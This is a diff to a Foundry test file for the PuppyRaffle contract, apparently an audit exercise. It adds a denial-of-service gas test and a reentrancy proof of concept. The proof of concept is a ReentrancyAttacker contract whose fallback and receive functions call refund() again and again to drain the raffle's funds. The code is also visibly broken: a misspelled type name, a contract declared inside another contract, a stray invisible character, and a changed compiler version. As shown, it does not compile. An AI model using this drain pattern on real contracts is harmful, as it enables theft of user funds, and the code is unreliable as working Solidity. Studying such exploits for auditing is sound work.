@@ -1,11 +1,11 @@
 // SPDX-License-Identifier: MIT
-pragma solidity ^0.7.6;
-pragma experimental ABIEncoderV2;
+pragma solidity ^0.8.30;
 
 import {Test, console} from "forge-std/Test.sol";
 import {PuppyRaffle} from "../src/PuppyRaffle.sol";
 
 contract PuppyRaffleTest is Test {
+
     PuppyRaffle puppyRaffle;
     uint256 entranceFee = 1e18;
     address playerOne = address(1);
@@ -213,4 +213,97 @@ contract PuppyRaffleTest is Test {
         puppyRaffle.withdrawFees();
         assertEq(address(feeAddress).balance, expectedPrizeAmount);
     }
+    function test_denialofservice() public {
+    // set a non-zero gas price
+    vm.txGasPrice(1 gwei);
+
+    uint256 players = 100; 
+    address[] memory allplayers = new address[](players);
+
+    for (uint256 i = 0; i < players; i++) {
+        allplayers[i] = address(uint160(i)); 
+    }
+
+    // measure gas for first 100 players
+    uint256 gasStart = gasleft();
+    puppyRaffle.enterRaffle{value: entranceFee * allplayers.length}(allplayers);
+    uint256 gasEnd = gasleft();
+
+    uint256 gasUnits = gasStart - gasEnd;
+    uint256 gasCost = gasUnits * tx.gasprice;
+    console.log("Gas units (first 100):", gasUnits);
+    console.log("Gas cost in wei (first 100):", gasCost);
+
+    // second batch of 100 players
+    address[] memory allplayerssecond = new address[](players);
+    for (uint256 i = 0; i < players; i++) {
+        allplayerssecond[i] = address(uint160(i + players)); 
+    }
+
+    uint256 gasStartSecond = gasleft();
+    puppyRaffle.enterRaffle{value: entranceFee * allplayerssecond.length}(allplayerssecond);
+    uint256 gasEndSecond = gasleft();
+
+    uint256 gasUnitsSecond = gasStartSecond - gasEndSecond;
+    uint256 gasCostSecond = gasUnitsSecond * tx.gasprice;
+    console.log("Gas units (second 100):", gasUnitsSecond);
+    console.log("Gas cost in wei (second 100):", gasCostSecond);
+    assert(gasCost < gasCostSecond);
+}
+function test_reentrancyRefund() public {
+    address[] memory players = new address[](4);
+    players[0] = playerOne;
+    players[1] = playerTwo;
+    players[2] = playerThree;
+    players[3] = playerFour;
+    puppyRaffle.enterRaffle{value: entranceFee * 4}(players);
+    //make the new instance of the attackecontract 
+    ReentracyAttacker attackercontract = new ReentrancyAttacker(puppyRaffle);
+    address attackUser = makeAddr("attackUser"); 
+    vm.deal(attackUser, 1 ether); 
+    // First log the start balance of the raffle balance and attarUser balance 
+    uint256 startingAttackContractBalace = address(attackercontract).balance; 
+    uint256 startingContractBalance = address(puppyRaffle).balance; 
+    // attack 
+    vm.prank(attackUser); 
+    attackercontract.attack{value: entranceFee}(); 
+    console.log("attackerContract balance: ", startingAttackContractBalace);
+    console.log("puppyRaffle balance: ", startingContractBalance);
+    console.log( "ending attackerContract balance: ", address(attackercontract).balance);
+    console.log("ending puppyRaffle balance: ", address(puppyRaffle).balance);
+}
+
+contract ReentrancyAttacker {
+    PuppyRaffle puppyRaffle;
+    uint256 entranceFee;
+    uint256 attackerIndex;
+    constructor(PuppyRaffle _puppyRaffle) {
+        puppyRaffle = _puppyRaffle;
+        entranceFee = puppyRaffle.entranceFee();
+    }
+​
+    function attack() public payable {
+        address[] memory players = new address[](1);
+        players[0] = address(this);
+        puppyRaffle.enterRaffle{value: entranceFee}(players);
+        attackerIndex = puppyRaffle.getActivePlayerIndex(address(this));
+        puppyRaffle.refund(attackerIndex);
+    }
+    function _stealMoney() internal {
+        if(address(puppyRaffle).balance >= entranceFee) {
+            puppyRaffle.refund(attackerIndex);
+        }
+
+    }
+    fallback() external payable {
+        _stealMoney(); 
+    }
+    receive() external payable {
+        _stealMoney(); 
+    }
+    
+}
+
+    
+       
 }
